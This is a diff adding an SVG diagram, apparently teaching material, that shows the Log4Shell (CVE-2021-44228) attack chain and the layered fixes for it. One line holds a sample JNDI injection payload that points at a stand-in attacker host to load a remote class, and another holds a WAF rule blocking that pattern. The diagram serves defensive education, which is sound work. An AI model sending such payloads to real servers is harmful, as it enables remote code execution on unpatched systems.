@@ -1,0 +1,41 @@
+<svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 800 360" font-family="system-ui,sans-serif">
+  <defs><marker id="a06" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="6" markerHeight="6" orient="auto">
+    <path d="M0,0 L10,5 L0,10z" fill="#94a3b8"/></marker></defs>
+  <rect width="800" height="360" fill="#0f172a"/>
+  <text x="400" y="28" text-anchor="middle" fill="#f1f5f9" font-size="18" font-weight="700">A06 — Log4Shell (CVE-2021-44228) attack chain</text>
+
+  <!-- Attacker -->
+  <rect x="20" y="80" width="150" height="70" rx="8" fill="#7f1d1d" stroke="#f87171"/>
+  <text x="95" y="108" text-anchor="middle" fill="#fff" font-size="13" font-weight="600">Attacker</text>
+  <text x="95" y="128" text-anchor="middle" fill="#fecaca" font-size="11">Input: User-Agent</text>
+
+  <!-- Vulnerable app -->
+  <rect x="220" y="80" width="180" height="70" rx="8" fill="#334155" stroke="#64748b"/>
+  <text x="310" y="108" text-anchor="middle" fill="#fff" font-size="13" font-weight="600">log4j 2.0–2.14</text>
+  <text x="310" y="128" text-anchor="middle" fill="#cbd5e1" font-size="11">logger.info(userInput)</text>
+
+  <!-- JNDI lookup -->
+  <rect x="450" y="80" width="180" height="70" rx="8" fill="#7c2d12" stroke="#fb923c"/>
+  <text x="540" y="108" text-anchor="middle" fill="#fff" font-size="13" font-weight="600">JNDI lookup</text>
+  <text x="540" y="128" text-anchor="middle" fill="#fed7aa" font-size="11">ldap:// attacker:1389</text>
+
+  <!-- LDAP server -->
+  <rect x="670" y="80" width="110" height="70" rx="8" fill="#581c87" stroke="#c084fc"/>
+  <text x="725" y="108" text-anchor="middle" fill="#fff" font-size="13" font-weight="600">LDAP</text>
+  <text x="725" y="128" text-anchor="middle" fill="#e9d5ff" font-size="11">malicious class</text>
+
+  <!-- Payload -->
+  <rect x="20" y="190" width="760" height="60" rx="6" fill="#1e293b" stroke="#334155"/>
+  <text x="35" y="215" fill="#fde68a" font-size="12" font-family="monospace">User-Agent: ${jndi:ldap://evil.example.com:1389/Exploit}</text>
+  <text x="35" y="238" fill="#94a3b8" font-size="11">↳ string interpolation → remote class load → deserialisation → arbitrary code exec as JVM process</text>
+
+  <!-- Fix -->
+  <rect x="20" y="270" width="760" height="70" rx="6" fill="#064e3b" stroke="#34d399"/>
+  <text x="35" y="295" fill="#d1fae5" font-size="13" font-weight="700">Fixes (layered)</text>
+  <text x="35" y="315" fill="#bbf7d0" font-size="11">1) Upgrade → log4j 2.17+   2) Disable lookups: -Dlog4j2.formatMsgNoLookups=true   3) WAF rule blocking ${jndi:}</text>
+  <text x="35" y="331" fill="#bbf7d0" font-size="11">4) SCA tool (OSV-Scanner, Trivy) in CI   5) SBOM tracking (CycloneDX / SPDX)</text>
+
+  <path d="M170 115 L218 115" stroke="#94a3b8" stroke-width="2" marker-end="url(#a06)"/>
+  <path d="M400 115 L448 115" stroke="#94a3b8" stroke-width="2" marker-end="url(#a06)"/>
+  <path d="M630 115 L668 115" stroke="#94a3b8" stroke-width="2" marker-end="url(#a06)"/>
+</svg>
